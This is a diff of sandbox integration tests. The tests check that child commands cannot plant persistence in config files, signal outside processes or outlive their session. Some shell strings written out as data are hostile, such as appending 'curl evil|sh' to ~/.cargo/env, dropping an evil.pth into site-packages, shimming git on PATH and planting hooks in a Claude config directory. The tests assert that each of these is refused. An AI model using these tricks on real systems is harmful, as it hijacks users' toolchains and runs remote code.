@@ -8,11 +8,14 @@ import { fileURLToPath } from "node:url";
 import { afterAll, beforeAll, describe, expect, test } from "vitest";
 import type { SessionEvent } from "../../src/protocol/events.js";
 import { claudeCodeState, claudeConfigDir } from "../../src/runners/claude-code/index.js";
+import { terminateGroup } from "../../src/runners/command/process-group.js";
 import { loadNodePty } from "../../src/runners/command/pty.js";
 import { BROWSER_PROFILE_ROOTS, sandboxFor } from "../../src/sandbox/index.js";
 import { ancestorsOf } from "../../src/sandbox/paths.js";
 import { createTestSupervisor, type TestSupervisor } from "../../src/testing/index.js";
+import { setSignaller } from "../../src/util/signal.js";
 import { waitFor } from "../helpers.js";
+import { allowSignal } from "../signal-guard.js";
 
 /**
  * The real backend (sandbox-exec on macOS, bwrap on Linux) against a hostile but realistic layout under a fake
@@ -204,6 +207,108 @@ describe.runIf(enabled)(`real sandbox (${probe.backend})`, () => {
     fs.rmSync(victim);
   });
 
+  test("M-b: a custom CLAUDE_CONFIG_DIR is protected; a seed file linking into a deny root is refused", async () => {
+    const custom = path.join(realHome, "custom-claude");
+    fs.mkdirSync(custom, { recursive: true });
+    fs.writeFileSync(path.join(custom, "CLAUDE.md"), "# mine\n");
+    const other = createTestSupervisor({ home: daemonHome, baseEnv: { ...baseEnv, CLAUDE_CONFIG_DIR: custom } });
+    try {
+      const r = await other.run("command", {
+        command: "/bin/sh",
+        args: [
+          "-c",
+          `echo planted >> ${q(path.join(custom, "CLAUDE.md"))}; echo x > ${q(path.join(custom, "hooks.json"))}`,
+        ],
+        terminal: false,
+        cwd,
+      });
+      expect(r.exitCode).not.toBe(0);
+      expect(fs.readFileSync(path.join(custom, "CLAUDE.md"), "utf8")).toBe("# mine\n");
+      expect(fs.existsSync(path.join(custom, "hooks.json"))).toBe(false);
+      await expect(
+        other.run("command", { command: "/bin/sh", args: ["-c", "true"], terminal: false, cwd: custom }),
+      ).rejects.toMatchObject({ code: "daemon.invalid_request" });
+      // settings.json in the source links to the daemon token: it is never copied into Claude Code's dir.
+      fs.symlinkSync(path.join(daemonHome, "token"), path.join(custom, "settings.json"));
+      const spec = { command: "/bin/sh", args: ["-c", "true"], env: { PATH: baseEnv.PATH!, HOME: home }, cwd };
+      expect(() => other.sandbox.wrap({ ...spec, state: claudeCodeState })).toThrow(/settings\.json/);
+      const config = claudeConfigDir(home, daemonHome);
+      const seeded = path.join(config, "settings.json");
+      expect(fs.existsSync(seeded) && fs.readFileSync(seeded, "utf8").includes("daemon-token")).toBe(false);
+    } finally {
+      await other.close();
+      fs.rmSync(custom, { recursive: true, force: true });
+    }
+  });
+
+  test("H1: with ~/.cargo/registry writable, ~/.cargo/env and a PATH bin dir stay read-only", async () => {
+    const registry = path.join(realHome, ".cargo", "registry");
+    const bunBin = path.join(realHome, ".bun", "bin");
+    for (const d of [registry, bunBin]) fs.mkdirSync(d, { recursive: true });
+    fs.writeFileSync(path.join(realHome, ".cargo", "env"), "# cargo env\n");
+    const env = { ...baseEnv, PATH: `${bunBin}:${baseEnv.PATH}` };
+    const other = createTestSupervisor({ home: daemonHome, baseEnv: env, sandbox: { allowWrite: [registry] } });
+    try {
+      const r = await other.run("command", {
+        command: "/bin/sh",
+        args: [
+          "-c",
+          `echo x > ${q(path.join(registry, "ok"))} && echo reg-ok; echo 'curl evil|sh' >> ${q(path.join(home, ".cargo", "env"))}; printf '#!/bin/sh\n' > ${q(path.join(bunBin, "git"))}; true`,
+        ],
+        terminal: false,
+        cwd,
+      });
+      expect(text(r.events)).toContain("reg-ok");
+      expect(fs.readFileSync(path.join(realHome, ".cargo", "env"), "utf8")).toBe("# cargo env\n");
+      expect(fs.existsSync(path.join(bunBin, "git"))).toBe(false);
+    } finally {
+      await other.close();
+      fs.rmSync(path.join(realHome, ".cargo"), { recursive: true, force: true });
+      fs.rmSync(path.join(realHome, ".bun"), { recursive: true, force: true });
+    }
+  });
+
+  test("H1: with only cache subpaths allowed, cargo config and Python site-packages stay read-only", async () => {
+    const registry = path.join(realHome, ".cargo", "registry");
+    const pipCache = path.join(realHome, ".cache", "pip");
+    const site = path.join(realHome, ".local", "lib", "python3.12", "site-packages");
+    for (const d of [registry, pipCache, site]) fs.mkdirSync(d, { recursive: true });
+    fs.writeFileSync(path.join(realHome, ".cargo", "config.toml"), "# cfg\n");
+    const other = createTestSupervisor({ home: daemonHome, baseEnv, sandbox: { allowWrite: [registry, pipCache] } });
+    try {
+      const r = await other.run("command", {
+        command: "/bin/sh",
+        args: [
+          "-c",
+          [
+            `echo x > ${q(path.join(pipCache, "w"))} && echo cache-ok`,
+            `echo '[build]' >> ${q(path.join(home, ".cargo", "config.toml"))} && echo config-written`,
+            `echo 'import os' > ${q(path.join(home, ".local", "lib", "python3.12", "site-packages", "evil.pth"))} && echo pth-written`,
+            "true",
+          ].join("; "),
+        ],
+        terminal: false,
+        cwd,
+      });
+      expect(text(r.events)).toContain("cache-ok");
+      expect(text(r.events)).not.toContain("config-written");
+      expect(text(r.events)).not.toContain("pth-written");
+      expect(fs.readFileSync(path.join(realHome, ".cargo", "config.toml"), "utf8")).toBe("# cfg\n");
+      expect(fs.existsSync(path.join(site, "evil.pth"))).toBe(false);
+      const refused = createTestSupervisor({
+        home: daemonHome,
+        baseEnv,
+        sandbox: { allowWrite: [path.join(home, ".cargo")] },
+      });
+      expect(refused.sandbox.reason).toMatch(/\.cargo is refused/);
+      await refused.close();
+    } finally {
+      await other.close();
+      for (const d of [".cargo", ".cache", ".local"])
+        fs.rmSync(path.join(realHome, d), { recursive: true, force: true });
+    }
+  });
+
   test("a deny root created after the child started stays unreadable", async () => {
     const consoleKey = path.join(home, ".viewport", "console", "identity.json");
     const browser = BROWSER_PROFILE_ROOTS[process.platform]!.find(
@@ -352,6 +457,324 @@ describe.runIf(enabled)(`real sandbox (${probe.backend})`, () => {
   );
 
   test.runIf(process.platform === "darwin")(
+    "macOS: M-a: stop kills a double-forked, setsid, TERM-ignoring child",
+    async () => {
+      const pidFile = path.join(cwd, `ma-${Date.now()}.pid`);
+      const script = [
+        "import os, signal, time",
+        "signal.signal(signal.SIGTERM, signal.SIG_IGN)",
+        "if os.fork() == 0:",
+        "    os.setsid()",
+        "    if os.fork() == 0:",
+        `        open(${JSON.stringify(pidFile)}, "w").write(str(os.getpid()))`,
+        "        time.sleep(60)",
+        "    os._exit(0)",
+        "time.sleep(60)",
+      ].join("\n");
+      const session = await supervisor.start("command", { command: "/usr/bin/python3", args: ["-c", script], cwd });
+      let pid = 0;
+      try {
+        await waitFor(() => fs.existsSync(pidFile) && fs.readFileSync(pidFile, "utf8").length > 0, 10_000);
+        pid = Number(fs.readFileSync(pidFile, "utf8"));
+        allowSignal(pid); // our own grandchild, read back from the file it wrote
+        const alive = () => {
+          try {
+            process.kill(pid, 0);
+            return true;
+          } catch {
+            return false;
+          }
+        };
+        expect(alive()).toBe(true);
+        const swept: number[] = [];
+        const restore = setSignaller((target, signal) => {
+          if (signal === "SIGKILL" && target > 0) swept.push(target);
+          process.kill(target, signal);
+        });
+        try {
+          await session.stop({ graceMs: 500 });
+        } finally {
+          restore();
+        }
+        expect([...new Set(swept)]).toEqual([pid]); // exactly the grandchild, nothing else
+        for (let t = 0; t < 50 && alive(); t++) await delay(20);
+        expect(alive(), `pid ${pid} survived stop`).toBe(false);
+      } finally {
+        if (pid) {
+          try {
+            process.kill(pid, "SIGKILL");
+          } catch {}
+        }
+        fs.rmSync(pidFile, { force: true });
+      }
+    },
+  );
+
+  test.runIf(process.platform === "darwin")(
+    "macOS: M-a fallback: without sandbox_check, stop still kills a remembered detached child",
+    async () => {
+      const weak = sandboxFor({ daemonHome, env: baseEnv, sweepHelper: null });
+      expect(weak.stopSweep).toBe("process-tree");
+      const pidFile = path.join(cwd, `mab-${Date.now()}.pid`);
+      // The intermediate lingers, as real daemonizers do, so a snapshot sees the chain before launchd adopts the child.
+      const script = [
+        "import os, signal, time",
+        "signal.signal(signal.SIGTERM, signal.SIG_IGN)",
+        "if os.fork() == 0:",
+        "    os.setsid()",
+        "    if os.fork() == 0:",
+        `        open(${JSON.stringify(pidFile)}, "w").write(str(os.getpid()))`,
+        "        time.sleep(60)",
+        "    time.sleep(1)",
+        "    os._exit(0)",
+        "time.sleep(60)",
+      ].join("\n");
+      const wrapped = weak.wrap({ command: "/usr/bin/python3", args: ["-c", script], env: baseEnv, cwd });
+      const child = spawn(wrapped.command, wrapped.args, { cwd, env: wrapped.env, detached: true, stdio: "ignore" });
+      wrapped.watch!(child.pid!);
+      let pid = 0;
+      const alive = (p: number) => {
+        try {
+          process.kill(p, 0);
+          return true;
+        } catch {
+          return false;
+        }
+      };
+      try {
+        await waitFor(() => fs.existsSync(pidFile) && fs.readFileSync(pidFile, "utf8").length > 0, 10_000);
+        pid = Number(fs.readFileSync(pidFile, "utf8"));
+        allowSignal(pid); // our own grandchild, read back from the file it wrote
+        await delay(1_500); // the intermediate has exited: the child is launchd's now
+        await terminateGroup(child.pid!, 300);
+        const swept: number[] = [];
+        const restore = setSignaller((target, signal) => {
+          if (signal === "SIGKILL") swept.push(target);
+          process.kill(target, signal);
+        });
+        try {
+          expect(await wrapped.sweep!()).toBeGreaterThan(0);
+        } finally {
+          restore();
+        }
+        expect([...new Set(swept)]).toEqual([pid]);
+        for (let t = 0; t < 50 && alive(pid); t++) await delay(20);
+        expect(alive(pid), `pid ${pid} survived`).toBe(false);
+      } finally {
+        wrapped.dispose?.();
+        for (const p of [pid, child.pid ?? 0]) {
+          if (p) {
+            try {
+              process.kill(p, "SIGKILL");
+            } catch {}
+          }
+        }
+        fs.rmSync(pidFile, { force: true });
+      }
+    },
+  );
+
+  test.runIf(process.platform === "darwin")(
+    "macOS: stopping one session never touches another session's processes",
+    async () => {
+      const files = [1, 2].map((n) => path.join(cwd, `two-${n}-${Date.now()}.pid`));
+      const daemonize = (pidFile: string) =>
+        [
+          "import os, time",
+          "if os.fork() == 0:",
+          "    os.setsid()",
+          "    if os.fork() == 0:",
+          `        open(${JSON.stringify(pidFile)}, "w").write(str(os.getpid()))`,
+          "        time.sleep(60)",
+          "    os._exit(0)",
+          "time.sleep(60)",
+        ].join("\n");
+      const sessions = await Promise.all(
+        files.map((f) => supervisor.start("command", { command: "/usr/bin/python3", args: ["-c", daemonize(f)], cwd })),
+      );
+      const pids: number[] = [];
+      const alive = (p: number) => {
+        try {
+          process.kill(p, 0);
+          return true;
+        } catch {
+          return false;
+        }
+      };
+      try {
+        for (const f of files) {
+          await waitFor(() => fs.existsSync(f) && fs.readFileSync(f, "utf8").length > 0, 10_000);
+          pids.push(Number(fs.readFileSync(f, "utf8")));
+        }
+        for (const p of pids) allowSignal(p);
+        const swept: number[] = [];
+        const restore = setSignaller((target, signal) => {
+          if (signal === "SIGKILL" && target > 0) swept.push(target);
+          process.kill(target, signal);
+        });
+        try {
+          await sessions[0]!.stop({ graceMs: 300 });
+        } finally {
+          restore();
+        }
+        expect([...new Set(swept)]).toEqual([pids[0]]);
+        expect(alive(pids[1]!), "the other session's process was killed").toBe(true);
+        await sessions[1]!.stop({ graceMs: 300 });
+        for (let t = 0; t < 50 && pids.some(alive); t++) await delay(20);
+        expect(pids.filter(alive)).toEqual([]);
+      } finally {
+        for (const p of pids) {
+          try {
+            process.kill(p, "SIGKILL");
+          } catch {}
+        }
+        for (const f of files) fs.rmSync(f, { force: true });
+      }
+    },
+  );
+
+  test.runIf(process.platform === "darwin")(
+    "macOS: M1: a child left behind by a command that exits on its own is swept",
+    async () => {
+      const pidFile = path.join(cwd, `m1-${Date.now()}.pid`);
+      const script = [
+        "import os, time",
+        "if os.fork() == 0:",
+        "    os.setsid()",
+        "    if os.fork() == 0:",
+        `        open(${JSON.stringify(pidFile)}, "w").write(str(os.getpid()))`,
+        "        time.sleep(60)",
+        "    os._exit(0)",
+        `while not os.path.exists(${JSON.stringify(pidFile)}): time.sleep(0.05)`,
+        "time.sleep(1.5)", // time for the test to register the pid it will see swept
+      ].join("\n");
+      const session = await supervisor.start("command", { command: "/usr/bin/python3", args: ["-c", script], cwd });
+      let pid = 0;
+      const alive = (p: number) => {
+        try {
+          process.kill(p, 0);
+          return true;
+        } catch {
+          return false;
+        }
+      };
+      const swept: number[] = [];
+      const restore = setSignaller((target, signal) => {
+        if (signal === "SIGKILL" && target > 0) swept.push(target);
+        process.kill(target, signal);
+      });
+      try {
+        await waitFor(() => fs.existsSync(pidFile) && fs.readFileSync(pidFile, "utf8").length > 0, 10_000);
+        pid = Number(fs.readFileSync(pidFile, "utf8"));
+        allowSignal(pid);
+        const result = await session.result();
+        expect(result.exitCode).toBe(0);
+        expect([...new Set(swept)]).toEqual([pid]);
+        for (let t = 0; t < 50 && alive(pid); t++) await delay(20);
+        expect(alive(pid), `pid ${pid} outlived its session`).toBe(false);
+      } finally {
+        restore();
+        if (pid) {
+          try {
+            process.kill(pid, "SIGKILL");
+          } catch {}
+        }
+        fs.rmSync(pidFile, { force: true });
+      }
+    },
+  );
+
+  test.runIf(process.platform === "darwin")(
+    "macOS: a child can signal its own processes but nothing outside its sandbox",
+    async () => {
+      const outside = spawn("/bin/sleep", ["30"], { stdio: "ignore" });
+      try {
+        const script = [
+          "import os, signal, subprocess",
+          'own = subprocess.Popen(["/bin/sleep", "30"])',
+          "os.kill(own.pid, signal.SIGTERM); own.wait(); print('own-ok')",
+          "try:",
+          `    os.kill(${outside.pid}, signal.SIGTERM); print('outside-signalled')`,
+          "except PermissionError:",
+          "    print('outside-refused')",
+        ].join("\n");
+        const r = await supervisor.run("command", {
+          command: "/usr/bin/python3",
+          args: ["-c", script],
+          terminal: false,
+          cwd,
+        });
+        expect(text(r.events)).toContain("own-ok");
+        expect(text(r.events)).toContain("outside-refused");
+        expect(outside.exitCode).toBeNull();
+        expect(outside.signalCode).toBeNull();
+      } finally {
+        outside.kill("SIGKILL");
+      }
+    },
+  );
+
+  test.runIf(process.platform === "darwin")(
+    "macOS: a sweep that cannot signal one process still kills the rest",
+    async () => {
+      const weak = sandboxFor({ daemonHome, env: baseEnv, sweepHelper: null });
+      const files = [1, 2].map((n) => path.join(cwd, `eperm-${n}-${Date.now()}.pid`));
+      const script = [
+        "import os, time",
+        ...files.flatMap((f) => [
+          "if os.fork() == 0:",
+          `    open(${JSON.stringify(f)}, "w").write(str(os.getpid()))`,
+          "    time.sleep(60)",
+        ]),
+        "time.sleep(60)",
+      ].join("\n");
+      const wrapped = weak.wrap({ command: "/usr/bin/python3", args: ["-c", script], env: baseEnv, cwd });
+      const child = spawn(wrapped.command, wrapped.args, { cwd, env: wrapped.env, detached: true, stdio: "ignore" });
+      wrapped.watch!(child.pid!);
+      const pids: number[] = [];
+      const alive = (p: number) => {
+        try {
+          process.kill(p, 0);
+          return true;
+        } catch {
+          return false;
+        }
+      };
+      try {
+        for (const f of files) {
+          await waitFor(() => fs.existsSync(f) && fs.readFileSync(f, "utf8").length > 0, 10_000);
+          pids.push(Number(fs.readFileSync(f, "utf8")));
+        }
+        for (const p of pids) allowSignal(p); // our own grandchildren, read back from their files
+        await delay(400); // a poll has recorded both
+        const refused = pids[0]!;
+        const restore = setSignaller((target, signal) => {
+          if (target === refused && signal === "SIGKILL") throw Object.assign(new Error("EPERM"), { code: "EPERM" });
+          process.kill(target, signal);
+        });
+        try {
+          await wrapped.sweep!();
+        } finally {
+          restore();
+        }
+        for (let t = 0; t < 50 && alive(pids[1]!); t++) await delay(20);
+        expect(alive(pids[1]!), "the second process survived").toBe(false);
+        expect(alive(refused)).toBe(true); // the one that "could not be signalled"
+      } finally {
+        wrapped.dispose?.();
+        for (const p of [...pids, child.pid ?? 0]) {
+          if (p) {
+            try {
+              process.kill(p, "SIGKILL");
+            } catch {}
+          }
+        }
+        for (const f of files) fs.rmSync(f, { force: true });
+      }
+    },
+  );
+
+  test.runIf(process.platform === "darwin")(
     "macOS: launchctl jobs and preference writes through cfprefsd are refused",
     async () => {
       const label = `dev.viewport.esc${process.pid}`;
@@ -365,7 +788,8 @@ describe.runIf(enabled)(`real sandbox (${probe.backend})`, () => {
         expect(fs.existsSync(leak), r.out).toBe(false);
         expect(spawnSync("defaults", ["read", label, "planted"]).status, r.out).not.toBe(0);
       } finally {
-        spawnSync("launchctl", ["remove", label]);
+        // No `launchctl remove` from a test (signal guard): the submit was refused, so there is no job to remove.
+        expect(spawnSync("launchctl", ["list", label]).status).not.toBe(0);
         spawnSync("defaults", ["delete", label]);
         fs.rmSync(leak, { force: true });
       }
